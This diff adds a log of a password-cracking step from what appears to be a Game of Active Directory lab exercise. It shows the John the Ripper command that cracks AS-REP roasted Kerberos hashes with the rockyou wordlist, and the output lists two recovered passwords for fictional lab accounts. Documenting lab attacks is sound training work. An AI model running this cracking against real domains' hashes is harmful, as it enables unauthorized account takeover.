@@ -1,0 +1,14 @@
+# 2026-06-27T05:50:19-10:00
+# phase: 4.2_initial-access
+# tag:   04_john-asrep-crack
+# command: john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_loot/asrep_hashes.txt
+---
+Using default input encoding: UTF-8
+Loaded 2 password hashes with 2 different salts (krb5asrep, Kerberos 5 AS-REP etype 17/18/23 [MD4 HMAC-MD5 RC4 / PBKDF2 HMAC-SHA1 AES 256/256 AVX2 8x])
+Will run 16 OpenMP threads
+Press Ctrl-C to abort, or send SIGUSR1 to john process for status
+iseedeadpeople   ($krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL)     
+fr3edom          ($krb5asrep$23$missandei@ESSOS.LOCAL)     
+2g 0:00:00:00 DONE (2026-06-27 05:50) 3.333g/s 2996Kp/s 3092Kc/s 3092KC/s freckles101..focker23
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
